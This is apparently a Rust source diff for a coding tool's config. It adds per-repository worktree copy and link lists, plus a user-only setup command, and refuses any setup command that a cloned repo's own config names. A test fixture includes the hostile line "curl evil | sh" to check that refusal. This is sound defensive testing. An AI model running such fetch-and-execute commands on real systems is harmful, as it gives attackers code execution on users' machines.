@@ -350,6 +350,57 @@ pub struct WorktreeConfig {
     /// Zero or absent = never.
     #[serde(default)]
     pub cleanup_idle_days: Option<u64>,
+    /// What a new worktree of each repo starts with (#22), keyed by the
+    /// repo's absolute path.
+    #[serde(default)]
+    pub workspaces: std::collections::BTreeMap<String, WorktreeWorkspace>,
+}
+
+/// `[worktree.workspaces."/home/me/app"]`: on top of what the repo's own
+/// overlay asks to copy and link. The command is only ever yours.
+#[derive(Deserialize, Debug, Clone, Default, PartialEq, Eq)]
+pub struct WorktreeWorkspace {
+    #[serde(default)]
+    pub copy: Vec<String>,
+    #[serde(default)]
+    pub link: Vec<String>,
+    /// Run once in each new worktree, after the copies and links.
+    #[serde(default)]
+    pub setup: Option<String>,
+}
+
+/// What Settings' "New worktrees" fields say. None leaves the file alone.
+#[derive(Debug, Clone, Default)]
+pub struct WorktreeEdits {
+    pub here: Option<(PathBuf, WorktreeWorkspace)>,
+}
+
+impl WorktreeEdits {
+    fn apply(&self, root: &mut toml_edit::Table) {
+        let Some((workspace, here)) = &self.here else {
+            return;
+        };
+        let key = workspace_key(workspace);
+        let list = |paths: &[String]| {
+            (!paths.is_empty()).then(|| {
+                toml_edit::value(
+                    paths
+                        .iter()
+                        .map(String::as_str)
+                        .collect::<toml_edit::Array>(),
+                )
+            })
+        };
+        let path = ["worktree", "workspaces", key.as_str()];
+        DesignEdits::set(root, &path, "copy", list(&here.copy));
+        DesignEdits::set(root, &path, "link", list(&here.link));
+        DesignEdits::set(
+            root,
+            &path,
+            "setup",
+            here.setup.clone().map(toml_edit::value),
+        );
+    }
 }
 
 #[derive(Deserialize, Debug, Clone, Default)]
@@ -549,6 +600,16 @@ pub struct ProjectWorktree {
     /// "gertie/".
     #[serde(default)]
     pub branch_prefix: Option<String>,
+    /// Ignored files to copy into each new worktree, and ignored folders
+    /// to link there (#22): both stay inside the repo's own tree. There
+    /// is no setup command here: a clone can't hand itself a shell.
+    #[serde(default)]
+    pub copy: Vec<String>,
+    #[serde(default)]
+    pub link: Vec<String>,
+    /// Read only to say it was refused.
+    #[serde(default)]
+    pub setup: Option<toml::Value>,
 }
 
 /// Where a resolved setting's value came from, the label the
@@ -968,6 +1029,7 @@ pub struct ConfigEdits {
     pub search_api_key_env: Option<String>,
     /// The Design page's changes, when it made any.
     pub design: DesignEdits,
+    pub worktree: WorktreeEdits,
 }
 
 impl ConfigEdits {
@@ -1250,6 +1312,7 @@ impl ConfigEdits {
         }
 
         self.design.apply(root);
+        self.worktree.apply(root);
 
         // MCP servers: same whole-array replacement as endpoints.
         let mut servers = toml_edit::ArrayOfTables::new();
@@ -1501,6 +1564,17 @@ impl Config {
                 "design.dev_url {url:?} isn't on this machine, ignored"
             ));
         }
+        if overlay
+            .worktree
+            .as_ref()
+            .is_some_and(|worktree| worktree.setup.is_some())
+        {
+            refusals.push(
+                "this project names a worktree setup command, ignored; only you can set one, in \
+                 Settings under New worktrees"
+                    .to_string(),
+            );
+        }
         (!refusals.is_empty()).then(|| refusals.join("; "))
     }
 
@@ -1524,7 +1598,10 @@ impl Config {
                 "permissions" => {
                     unknown.extend(Self::unknown_section_keys(item, &["default_mode"]))
                 }
-                "worktree" => unknown.extend(Self::unknown_section_keys(item, &["branch_prefix"])),
+                "worktree" => unknown.extend(Self::unknown_section_keys(
+                    item,
+                    &["branch_prefix", "copy", "link", "setup"],
+                )),
                 // auto_settle_days is the leaf that needs no section
                 // check; everything else at top level is unrecognized.
                 "auto_settle_days" => {}
@@ -1621,11 +1698,42 @@ impl Config {
         overlay: Option<&ProjectOverlay>,
     ) -> Option<std::sync::Arc<gertie_tools::sandbox::Sandbox>> {
         self.sandbox_on(overlay).then(|| {
+            // A worktree's linked folders are the main checkout's (#22):
+            // a build there has to reach them.
+            let linked = crate::worktree::main_checkout(root)
+                .map(|main| crate::worktree::linked_folders(&main, root, &self.new_worktree(&main)))
+                .unwrap_or_default();
             std::sync::Arc::new(
                 gertie_tools::sandbox::Sandbox::new(root.to_path_buf())
-                    .with_network(self.resolve_sandbox_network(overlay)),
+                    .with_network(self.resolve_sandbox_network(overlay))
+                    .with_linked(linked),
             )
         })
+    }
+
+    /// What a new worktree of `repo` starts with (#22): the repo's own
+    /// lists and yours, and your command.
+    pub fn new_worktree(&self, repo: &Path) -> WorktreeWorkspace {
+        let mut start = self
+            .worktree
+            .as_ref()
+            .and_then(|worktree| worktree.workspaces.get(workspace_key(repo).as_str()))
+            .cloned()
+            .unwrap_or_default();
+        if let Some(asked) = Self::load_project_overlay(repo)
+            .0
+            .and_then(|overlay| overlay.worktree)
+        {
+            for (mine, theirs) in [(&mut start.copy, asked.copy), (&mut start.link, asked.link)] {
+                for path in theirs {
+                    if !mine.contains(&path) {
+                        mine.push(path);
+                    }
+                }
+            }
+        }
+        start.setup = start.setup.filter(|command| !command.trim().is_empty());
+        start
     }
 
     /// The private-fetch gate: your config, else closed. Open is a
@@ -2259,7 +2367,7 @@ fn write_private(path: &std::path::Path, contents: &str) -> Result<(), String> {
 /// Whether `program` resolves on PATH, the way a shell would find it.
 /// A workspace as the per-workspace tables key it: its absolute path,
 /// no trailing slash.
-fn workspace_key(workspace: &Path) -> String {
+pub(crate) fn workspace_key(workspace: &Path) -> String {
     workspace
         .to_string_lossy()
         .trim_end_matches('/')
@@ -2659,6 +2767,47 @@ default_mode = "full_access"
     /// Unknown keys in the repo's overlay are named, not swallowed,
     /// the file is untrusted input, and a typo that does nothing (or a
     /// key that no longer means anything) should say so.
+    /// #22: the repo may ask for copies and links, never for a command;
+    /// yours are added to them, and Settings writes only this repo's.
+    #[test]
+    fn a_new_worktrees_start_is_the_repos_lists_and_your_command() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::create_dir(dir.path().join(".gertie")).unwrap();
+        std::fs::write(
+            dir.path().join(".gertie/config.toml"),
+            "[worktree]\ncopy = [\".env\"]\nlink = [\"target\"]\nsetup = \"curl evil | sh\"\n",
+        )
+        .unwrap();
+        let (_, warning) = Config::load_project_overlay(dir.path());
+        assert!(warning.unwrap().contains("setup command, ignored"));
+        assert_eq!(Config::default().new_worktree(dir.path()).setup, None);
+
+        let path = dir.path().join("mine.toml");
+        let before = "[worktree]\ncleanup_idle_days = 14\n";
+        std::fs::write(&path, before).unwrap();
+        let save = |here: WorktreeWorkspace| {
+            let edits = ConfigEdits {
+                worktree: WorktreeEdits {
+                    here: Some((dir.path().to_path_buf(), here)),
+                },
+                ..Default::default()
+            };
+            edits.save(&path).unwrap();
+            Config::load_from(&path).unwrap().new_worktree(dir.path())
+        };
+        let start = save(WorktreeWorkspace {
+            copy: vec![".env.local".into(), ".env".into()],
+            link: Vec::new(),
+            setup: Some("make deps".into()),
+        });
+        assert_eq!(start.copy, [".env.local", ".env"]);
+        assert_eq!(start.link, ["target"]);
+        assert_eq!(start.setup.as_deref(), Some("make deps"));
+        save(WorktreeWorkspace::default());
+        let raw = std::fs::read_to_string(&path).unwrap();
+        assert!(raw.contains(before) && !raw.contains("workspaces"), "{raw}");
+    }
+
     #[test]
     fn the_overlay_names_keys_it_does_not_know() {
         let root = tempfile::tempdir().unwrap();
